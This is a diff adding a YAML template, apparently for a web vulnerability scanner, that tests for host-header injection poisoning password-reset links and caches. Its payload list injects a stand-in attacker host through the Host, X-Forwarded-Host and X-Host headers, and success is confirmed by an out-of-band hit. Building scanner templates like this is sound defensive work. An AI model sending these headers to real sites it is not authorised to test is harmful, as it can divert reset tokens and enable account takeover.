@@ -1,0 +1,32 @@
+id: hosthdr-reset-poison
+vuln_class: host-header
+title: Host header injection poisoning absolute links/cache
+tech_signature:
+  surface:
+  - reset
+  - password
+  - link
+  - email
+  - cache
+  backend: []
+injection_points:
+- in: header
+  field: Host|X-Forwarded-Host|X-Host
+payloads:
+- 'Host: attacker.tld'
+- 'Host: victim.tld:@attacker.tld'
+- 'X-Forwarded-Host: attacker.tld'
+mutations: []
+oracle:
+  type: oob-interaction
+  signal: a generated absolute URL (email link, redirect, cached resource) points
+    at the injected host, proven by an OOB hit
+  detect:
+    oob_hit: true
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: generic-technique
+  ref: host header injection
